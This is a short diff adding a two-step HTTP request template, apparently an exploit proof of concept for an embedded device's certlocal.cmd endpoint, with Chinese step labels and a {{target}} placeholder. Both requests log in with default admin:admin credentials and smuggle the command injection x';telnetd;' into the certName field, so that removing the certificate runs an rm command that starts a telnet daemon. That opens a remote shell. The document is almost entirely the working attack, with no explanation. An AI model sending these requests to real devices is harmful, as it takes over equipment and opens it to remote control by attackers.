@@ -1,0 +1,14 @@
+[Step 1 创建同名条目]
+GET /certlocal.cmd?action=add&certName=x%27%3Btelnetd%3B%27 HTTP/1.1
+Host: {{target}}
+Authorization: Basic YWRtaW46YWRtaW4=
+Content-Length: 0
+Connection: close
+
+
+[Step 2 remove触发rm注入]
+GET /certlocal.cmd?action=remove&certName=x%27%3Btelnetd%3B%27 HTTP/1.1
+Host: {{target}}
+Authorization: Basic YWRtaW46YWRtaW4=
+Content-Length: 0
+Connection: close
